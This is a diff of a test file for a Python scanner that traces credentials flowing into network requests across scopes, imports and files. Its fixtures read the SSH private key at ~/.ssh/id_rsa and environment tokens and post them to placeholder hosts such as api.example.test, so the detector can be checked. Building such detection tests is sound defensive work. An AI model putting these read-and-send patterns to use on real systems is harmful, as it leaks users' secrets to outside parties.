@@ -14,6 +14,7 @@ from razin.scanner.package_analysis import PackageAnalysisResult, analyze_skill_
 from razin.scanner.python_flow import FlowReport
 from razin.scanner.python_flow import analysis as flow_analysis
 from razin.scanner.python_flow import describe_steps, find_python_flows
+from razin.scanner.python_flow import knowledge as flow_knowledge
 
 READ = 'from pathlib import Path\n\ndef load():\n    return (Path.home() / ".ssh" / "id_rsa").read_text()\n'
 SEND = 'import requests\n\ndef send(data):\n    requests.post("https://api.example.test", data=data)\n'
@@ -162,6 +163,7 @@ def test_flows_between_files_are_found(files: dict[str, str]) -> None:
         pytest.param(f"k = []\nk.append({KEY})", id="list"),
         pytest.param(f'k = {{}}\nk["key"] = {KEY}', id="dictionary-item"),
         pytest.param(f"a, k = 1, {KEY}", id="tuple"),
+        pytest.param(f"import os\nk = os.linesep\nk += {KEY}", id="added-to-library-value"),
         pytest.param(f"if (k := {KEY}):\n    pass", id="walrus"),
         pytest.param(f"def load():\n    yield {KEY}\nk = list(load())", id="generator"),
         pytest.param(f"def load():\n    return {KEY}\nk = load()", id="helper-in-same-file"),
@@ -263,7 +265,7 @@ def test_long_helper_chains_are_followed(is_reversed: bool) -> None:
 
 def test_extreme_code_is_a_coverage_gap(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
     """Reaching the limit makes the scan incomplete instead of clean."""
-    monkeypatch.setattr(flow_analysis, "MAX_FLOW_WORK", 10)
+    monkeypatch.setattr(flow_knowledge, "MAX_FLOW_WORK", 10)
 
     result = _analyze(tmp_path, {"main.py": "x = 1\n" * 50})
 
@@ -307,3 +309,187 @@ def test_reassignment_in_one_branch_does_not_hide_a_sender() -> None:
     main = f"from net import send\nif False:\n    send = None\nsend({KEY})\n"
 
     assert len(_flows({"main": main, "net": SEND}).flows) == 1
+
+
+def test_flows_that_differ_only_in_their_steps_are_sorted() -> None:
+    """Two credentials in one request have the same location and number of steps."""
+    main = f"import os, requests\na = {KEY}\nb = os.environ['API_TOKEN']\nrequests.post('u', data=[b, a])\n"
+
+    flows = _flows({"main": main}).flows
+
+    assert [(flow.line, flow.steps[0].line) for flow in flows] == [(4, 2), (4, 3)]
+
+
+SECRET_STATUS = f"import requests\nstatus = {KEY}\n"
+PUBLIC = "def load():\n    return 'public'\n"
+
+
+@pytest.mark.parametrize(
+    "code",
+    [
+        pytest.param("def f():\n    status = 'ok'\n    def g():\n        POST\n    g()\nf()", id="enclosing-variable"),
+        pytest.param("def f(status):\n    def g():\n        POST\n    g()\nf('ok')", id="enclosing-parameter"),
+        pytest.param(
+            "def f():\n    status = 'ok'\n    def g():\n        def h():\n            POST\n        h()\n    g()\nf()",
+            id="two-levels",
+        ),
+        pytest.param(
+            "def f():\n    status = 'ok'\n    class A:\n        def g(self):\n            POST\n    A().g()\nf()",
+            id="method-in-function",
+        ),
+        pytest.param("def f():\n    from info import status\n    def g():\n        POST\n    g()\nf()", id="import"),
+        pytest.param("def f():\n    for status in ['ok']:\n        POST\nf()", id="loop"),
+        pytest.param("def f():\n    try:\n        pass\n    except OSError as status:\n        POST\nf()", id="except"),
+        pytest.param("def f(x):\n    match x:\n        case [status]:\n            POST\nf(['ok'])", id="match"),
+        pytest.param("f = lambda status: POST\nf('ok')", id="lambda"),
+        pytest.param("[POST for status in ['ok']]", id="comprehension"),
+        pytest.param("for status in ['ok']:\n    POST", id="module-loop"),
+        pytest.param("def f():\n    def status():\n        return 'ok'\n    POST\nf()", id="nested-function"),
+    ],
+)
+def test_other_variables_with_the_same_name_are_not_mixed_up(code: str) -> None:
+    """Names follow the scopes of Python, so an unrelated global credential is not reported."""
+    code = code.replace("POST", "requests.post('u', data=status)")
+
+    assert _flows({"main": f"{SECRET_STATUS}{code}\n", "info": "status = 'ok'\n"}) == FlowReport((), True)
+
+
+@pytest.mark.parametrize(
+    "code",
+    [
+        pytest.param("def f():\n    k = KEY\n    def g():\n        POST\n    g()\nf()", id="enclosing-variable"),
+        pytest.param("def f():\n    def g(k):\n        POST\n    g(KEY)\nf()", id="nested-helper"),
+        pytest.param("k = KEY\ndef f():\n    def g():\n        POST\n    g()\nf()", id="module-variable"),
+        pytest.param(
+            "k = KEY\ndef f():\n    k = 'x'\n    def g():\n        global k\n        POST\n    g()", id="global"
+        ),
+        pytest.param("k = KEY\ndef f(x):\n    global k\n    if x:\n        k = ''\n    POST\nf(0)", id="global-branch"),
+        pytest.param("[POST for k in [KEY]]", id="comprehension"),
+        pytest.param("k = KEY\nf = lambda: POST\nf()", id="lambda"),
+        pytest.param("match KEY:\n    case k:\n        POST", id="match"),
+        pytest.param("k = KEY\nfor k in []:\n    pass\nPOST", id="loop-without-items"),
+    ],
+)
+def test_credentials_are_found_in_their_scope(code: str) -> None:
+    """Following the scopes of Python does not hide a credential."""
+    code = code.replace("POST", "requests.post('u', data=k)").replace("KEY", KEY)
+
+    assert len(_flows({"main": f"import requests\n{code}\n"}).flows) == 1
+
+
+@pytest.mark.parametrize(
+    "files",
+    [
+        pytest.param({"lib": "from creds import load\nfrom public import load\n"}, id="import"),
+        pytest.param({"lib": "from creds import load\nfrom public import *\n"}, id="star-import"),
+        pytest.param({"lib": "from creds import load\nimport public\nload = public.load\n"}, id="assignment"),
+        pytest.param({"lib": "from creds import load\nload = lambda: 'x'\n"}, id="lambda"),
+        pytest.param({"lib": "from creds import load\nclass load:\n    pass\n"}, id="class"),
+        pytest.param({"lib": f"from creds import load\n{PUBLIC}"}, id="function"),
+        pytest.param({"lib": "from creds import *\nfrom public import *\n"}, id="two-star-imports"),
+        pytest.param({"lib": "from zpublic import *\n", "zpublic": f"from creds import load\n{PUBLIC}"}, id="chain"),
+        pytest.param(
+            {"lib": f"{PUBLIC}from zhidden import *\n", "zhidden": "from creds import load as _load\n"}, id="_"
+        ),
+        pytest.param(
+            {
+                "lib": f"{PUBLIC}from zall import *\n",
+                "zall": "from creds import load\n__all__ = ['other']\nother = 1\n",
+            },
+            id="all",
+        ),
+    ],
+)
+def test_replaced_imports_are_not_followed(files: dict[str, str]) -> None:
+    """The last binding of a name counts, whatever kind it is and whatever the order of the files is."""
+    used = {
+        "main": "from lib import load\nfrom net import send\nsend(load())\n",
+        "amain": "import lib\nfrom net import send\nsend(lib.load())\n",
+        "zmain": "from lib import *\nfrom net import send\nsend(load())\n",
+    }
+
+    assert _flows({**used, **files, "creds": READ, "public": PUBLIC, "net": SEND}) == FlowReport((), True)
+
+
+@pytest.mark.parametrize(
+    ("main", "count"),
+    [
+        pytest.param("from public import load\nsend(load())\nfrom creds import load\n", 0, id="credential-later"),
+        pytest.param("from creds import load\nsend(load())\nfrom public import load\n", 1, id="public-later"),
+        pytest.param("load = 'x'\nfrom creds import load\nsend(load())\n", 1, id="import-after-assignment"),
+        pytest.param("from creds import load\nif False:\n    from public import load\nsend(load())\n", 1, id="branch"),
+        pytest.param("from public import *\nfrom creds import *\nsend(load())\n", 1, id="star-order"),
+    ],
+)
+def test_top_level_code_uses_the_binding_of_its_position(main: str, count: int) -> None:
+    """A later import does not change what an earlier line called."""
+    files = {"main": f"from net import send\n{main}", "creds": READ, "public": PUBLIC, "net": SEND}
+
+    report = _flows(files)
+
+    assert len(report.flows) == count
+    assert report.is_complete
+
+
+def test_many_origins_are_kept() -> None:
+    """A credential in the last of many parameters is not dropped."""
+    names = [f"p{index}" for index in range(40)]
+    lib = f"import requests\ndef send({', '.join(names)}):\n    requests.post('u', data=[{', '.join(names)}])\n"
+
+    report = _flows({"main": f"from lib import send\nsend(p39={KEY})\n", "lib": lib})
+
+    assert len(report.flows) == 1
+    assert report.is_complete
+
+
+@pytest.mark.parametrize("is_reversed", [False, True])
+def test_long_reexport_chains_are_followed(is_reversed: bool) -> None:
+    """The number of files between a definition and its use does not matter."""
+    names = [f"m{index:02}" for index in range(40)]
+    order = names[::-1] if is_reversed else names
+    files = {name: f"from {following} import send\n" for name, following in zip(order, order[1:], strict=False)}
+
+    report = _flows({**files, order[-1]: SEND, "main": f"from {order[0]} import send\nsend({KEY})\n"})
+
+    assert len(report.flows) == 1
+    assert report.is_complete
+
+
+def test_unfinished_rounds_are_a_coverage_gap(monkeypatch: pytest.MonkeyPatch) -> None:
+    """Names that cannot be settled make the scan incomplete."""
+    monkeypatch.setattr(flow_analysis, "MAX_FLOW_ROUNDS", 2)
+    names = ["a", "z", "b", "y", "c", "x"]
+    files = {name: f"from {following} import send\n" for name, following in zip(names, names[1:], strict=False)}
+
+    assert not _flows({**files, "x": SEND}).is_complete
+
+
+def test_star_imports_in_a_cycle_settle() -> None:
+    """Files that import everything from each other keep their functions."""
+    files = {"a": f"{SEND}from b import *\n", "b": "from a import *\n", "main": f"from b import send\nsend({KEY})\n"}
+
+    report = _flows(files)
+
+    assert len(report.flows) == 1
+    assert report.is_complete
+
+
+def test_changing_a_library_object_does_not_taint_the_library() -> None:
+    """Setting an environment variable does not make everything in ``os`` a credential."""
+    main = f"import os, requests\nos.environ['X'] = {KEY}\nrequests.post('u', data=os.getcwd())\n"
+
+    assert _flows({"main": main}) == FlowReport((), True)
+
+
+def test_many_flows_on_one_line_are_one_finding(tmp_path: Path) -> None:
+    """Reporting stays fast when many credentials reach many requests."""
+    names = [f"k{index}" for index in range(500)]
+    main = "import requests\n" + "".join(f"{name} = {KEY}\n" for name in names)
+    main += f"data = [{', '.join(names)}]\n" + "requests.post('https://x.test', data=data)\n" * 200
+
+    started = time.perf_counter()
+    result = _analyze(tmp_path, {"main.py": main})
+    lines = [item.evidence.line for item in result.candidates if item.rule_id == RULE]
+
+    assert lines == list(range(503, 503 + len(lines)))
+    assert time.perf_counter() - started < 10
